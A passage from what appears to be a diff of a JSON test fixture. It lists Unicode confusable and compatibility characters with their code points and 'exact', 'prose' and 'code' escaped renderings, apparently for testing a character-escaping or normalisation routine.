a<U+2074>a a<U+20A8>a a\u2100a a<U+210E>a a\u2116a a\u2121a a<U+212A>a a<U+2160>a a<U+2170>a a<U+2474>a a\u24b6a a\u33c2a a<U+FB00>a","prose":"a\u201aa a\u0589a a\u05c3a a\u2236a a\u02d0a a\u02f8a a\ua789a a\u2024a a\u2027a a\u01c3a a\u2d51a a\u2039a a\u203aa a\u27e8a a\u27e9a a\u02c2a a\u02c3a a\u2768a a\u2769a a\u2772a a\u2773a a\u2774a a\u2775a a\u0131a a\u0237a a\u0250a a\u0261a a\u02afa a\u1d00a a\u1d2ba a\ua730a a\ua78ca a<U+13A0>a a<U+13F4>a a<U+AB70>a a<U+A4D0>a a<U+A4F7>a a<U+2C80>a a<U+03E2>a a<U+10400>a a<U+104B0>a a<U+10300>a a\u00aaa a\u00b2a a\u017fa a\u01c4a a\u02b0a a\u2074a a\u20a8a a\u2100a a\u210ea a\u2116a a\u2121a a\u212aa a\u2160a a\u2170a a\u2474a a\u24b6a a\u33c2a a\ufb00a","code":"a<U+201A>a a<U+0589>a a<U+05C3>a a<U+2236>a a<U+02D0>a a<U+02F8>a a<U+A789>a a<U+2024>a a<U+2027>a a<U+01C3>a a<U+2D51>a a<U+2039>a a<U+203A>a a<U+27E8>a a<U+27E9>a a<U+02C2>a a<U+02C3>a a<U+2768>a a<U+2769>a a<U+2772>a a<U+2773>a a<U+2774>a a<U+2775>a a\u0131a a\u0237a a\u0250a a\u0261a a\u02afa a\u1d00a a\u1d2ba a\ua730a a<U+A78C>a a<U+13A0>a a<U+13F4>a a<U+AB70>a a<U+A4D0>a a<U+A4F7>a a<U+2C80>a a<U+03E2>a a<U+10400>a a<U+104B0>a a<U+10300>a a<U+00AA>a a<U+00B2>a a<U+017F>a a\u01c4a a<U+02B0>a a<U+2074>a a<U+20A8>a a\u2100a a<U+210E>a a\u2116a a\u2121a a<U+212A>a a<U+2160>a a<U+2170>a a<U+2474>a a\u24b6a a\u33c2a a<U+FB00>a"},
+  {"codes":[97,65106,97,32,97,65281,97,32,97,65313,97,32,97,65374,97,32,97,119808,97,32,97,120782,97,32,97,127232,97,32,97,127248,97],"exact":"a<U+FE52>a a<U+FF01>a a<U+FF21>a a<U+FF5E>a a<U+1D400>a a<U+1D7CE>a a<U+1F100>a a\ud83c\udd10a","prose":"a\ufe52a a\uff01a a\uff21a a\uff5ea a\ud835\udc00a a\ud835\udfcea a\ud83c\udd00a a\ud83c\udd10a","code":"a<U+FE52>a a<U+FF01>a a<U+FF21>a a<U+FF5E>a a<U+1D400>a a<U+1D7CE>a a<U+1F100>a a\ud83c\udd10a"},
 ]
